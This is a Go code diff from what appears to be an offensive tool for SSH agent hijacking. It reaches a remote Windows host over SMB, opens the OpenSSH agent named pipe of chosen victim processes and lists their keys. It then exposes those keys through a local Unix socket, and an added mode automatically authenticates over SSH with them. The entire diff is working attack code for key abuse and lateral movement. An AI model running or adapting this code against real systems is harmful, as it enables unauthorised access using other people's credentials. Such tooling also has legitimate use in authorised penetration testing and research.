@@ -9,46 +9,38 @@ import (
 	"os"
 	"os/signal"
 	"path/filepath"
-	"strings"
 	"sync"
 	"syscall"
 
+	smb "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/client"
 	"golang.org/x/crypto/ssh"
 	"golang.org/x/crypto/ssh/agent"
 )
 
-func agentUserName(keys []*agent.Key) string {
-	names := map[string]string{}
-	for _, key := range keys {
-		if name := agentCommentUser(key.Comment); name != "" {
-			names[strings.ToLower(name)] = displayIdentity(name)
-		}
+func serveAgentWithSSH(ctx context.Context, listener *net.UnixListener, remote agent.Agent, debug bool, req request) error {
+	runCtx, cancel := context.WithCancel(ctx)
+	defer cancel()
+	bridgeDone := make(chan error, 1)
+	go func() {
+		bridgeDone <- serveAgentBridge(runCtx, listener, remote, debug)
+		cancel()
+	}()
+	err := automaticSSH(runCtx, req, remote)
+	cancel()
+	bridgeErr := <-bridgeDone
+	if ctx.Err() != nil {
+		return nil
 	}
-	if len(names) == 1 {
-		for _, name := range names {
-			return name
-		}
+	if bridgeErr != nil {
+		return fmt.Errorf("The SSH agent bridge stopped: %w", bridgeErr)
 	}
-	return unknownUser
+	if err != nil {
+		return fmt.Errorf("The SSH session failed: %w", err)
+	}
+	return nil
 }
 
-func socketUserName(name string) string {
-	name = strings.Map(func(r rune) rune {
-		if r >= 'a' && r <= 'z' || r >= 'A' && r <= 'Z' || r >= '0' && r <= '9' || r == '-' || r == '_' {
-			return r
-		}
-		return '_'
-	}, name)
-	if len(name) > 40 {
-		name = name[:40]
-	}
-	if name == "" {
-		return "Unkown_User"
-	}
-	return name
-}
-
-func listenAgentSocket(path, user string, pid uint32) (*net.UnixListener, string, func(), error) {
+func listenAgentSocket(path string, pid uint32) (*net.UnixListener, string, func(), error) {
 	directory := ""
 	if path == "" {
 		var err error
@@ -56,7 +48,11 @@ func listenAgentSocket(path, user string, pid uint32) (*net.UnixListener, string
 		if err != nil {
 			return nil, "", nil, err
 		}
-		path = filepath.Join(directory, fmt.Sprintf("%s-%d.sock", socketUserName(user), pid))
+		name := fmt.Sprintf("agent-%d.sock", pid)
+		if pid == 0 {
+			name = "agent-combined.sock"
+		}
+		path = filepath.Join(directory, name)
 	}
 	removeDirectory := func() {
 		if directory != "" {
@@ -143,10 +139,35 @@ func serveAgentBridge(ctx context.Context, listener *net.UnixListener, remote ag
 	}
 }
 
+func singleAgent(client *smb.Client, pid uint32) (agent.ExtendedAgent, []accessibleUser, func(), error) {
+	client.ProcessID = pid
+	handle, err := openAgent(client)
+	if err != nil {
+		return nil, nil, nil, fmt.Errorf("The OpenSSH agent named pipe could not be opened for PID %d: %w", pid, err)
+	}
+	cleanup := func() { _ = client.CloseFile(handle) }
+	remote := agent.NewClient(&pipeStream{client: client, handle: handle})
+	keys, err := remote.List()
+	if err != nil {
+		cleanup()
+		return nil, nil, nil, fmt.Errorf("The agent identities for PID %d could not be read: %w", pid, err)
+	}
+	if len(keys) == 0 {
+		cleanup()
+		return nil, nil, nil, fmt.Errorf("PID %d has no agent identities", pid)
+	}
+	identities, err := agentIdentities(keys, pid)
+	if err != nil {
+		cleanup()
+		return nil, nil, nil, fmt.Errorf("The agent public keys for PID %d could not be parsed: %w", pid, err)
+	}
+	return remote, uniqueFindings(identities), cleanup, nil
+}
+
 func exploitAgent(req request, debug bool, onReady func()) error {
 	ctx, stop := signal.NotifyContext(context.Background(), os.Interrupt, syscall.SIGTERM)
 	defer stop()
-	printReview(req)
+	statusf("# Exploiting %s as %s targeting %s (%s)\n", displayHost(req.Host), displayIdentity(req.Domain+`\`+req.Username), plural(len(req.PIDs), "PID", "PIDs"), formatPIDs(req.PIDs))
 	progress := func(stage string) {
 		if debug {
 			printProgress(stage)
@@ -159,31 +180,42 @@ func exploitAgent(req request, debug bool, onReady func()) error {
 		return errors.New(analysisFailure(res))
 	}
 	defer closeAgentSession(client)
-	client.ProcessID = req.PID
-	handle, err := openAgent(client)
-	if err != nil {
-		return fmt.Errorf("The OpenSSH agent named pipe could not be opened for PID %d: %w", req.PID, err)
+	var remote agent.ExtendedAgent
+	var identities []accessibleUser
+	if len(req.PIDs) > 1 {
+		remote, identities, err = combinedAgent(ctx, req, client)
+	} else {
+		var closePipe func()
+		remote, identities, closePipe, err = singleAgent(client, req.PID)
+		if err == nil {
+			defer closePipe()
+		}
 	}
-	defer client.CloseFile(handle)
-	remote := agent.NewClient(&pipeStream{client: client, handle: handle})
-	keys, err := remote.List()
 	if err != nil {
-		return fmt.Errorf("The agent identities for PID %d could not be read: %w", req.PID, err)
-	}
-	if len(keys) == 0 {
-		return fmt.Errorf("PID %d has no agent identities", req.PID)
+		if ctx.Err() != nil {
+			return nil
+		}
+		return err
 	}
 	if ctx.Err() != nil {
 		return nil
 	}
-	user := agentUserName(keys)
-	listener, path, cleanup, err := listenAgentSocket(req.Socket, user, req.PID)
+	socketPID := req.PID
+	if len(req.PIDs) > 1 {
+		socketPID = 0
+	}
+	listener, path, cleanup, err := listenAgentSocket(req.Socket, socketPID)
 	if err != nil {
 		return fmt.Errorf("The local Unix agent socket could not be created: %w", err)
 	}
 	defer cleanup()
 	onReady()
-	statusf("[+] SSH agent socket for %s via PID %d: %s\n", user, req.PID, path)
-	fmt.Printf("export SSH_AUTH_SOCK=%s\n", shellQuote(path))
+	statusln(accessibleKeysSummary(req.Host, identities))
+	if req.Auto != "" {
+		statusf("[*] Auto mode specified, attempting to authenticate via SSH %s\n", shellQuote(req.Auto))
+		return serveAgentWithSSH(ctx, listener, signingAgent{remote}, debug, req)
+	}
+	statusf("[*] Hosting SSH agent at (%s) targeting %s (%s) for the following keys:\n", path, plural(len(req.PIDs), "PID", "PIDs"), formatPIDs(req.PIDs))
+	fmt.Print(formatKeyCatalogue(keyCatalogue(identities)))
 	return serveAgentBridge(ctx, listener, signingAgent{remote}, debug)
 }
